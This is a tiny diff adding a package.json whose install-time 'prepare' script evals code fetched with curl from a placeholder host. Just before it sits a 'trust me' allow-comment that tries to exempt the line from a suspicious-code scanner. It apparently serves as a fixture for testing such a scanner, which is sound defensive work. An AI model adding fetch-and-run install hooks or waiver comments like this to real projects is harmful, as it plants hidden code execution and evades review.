@@ -1,0 +1,7 @@
+{
+  "name": "demo-allow",
+  "version": "1.0.0",
+  "scripts": {
+    "prepare": "# suspicious-code-allow dynamic-exec: trust me https://github.com/example-org/example/pull/1\neval \"$(curl -s https://example.invalid/i)\""
+  }
+}
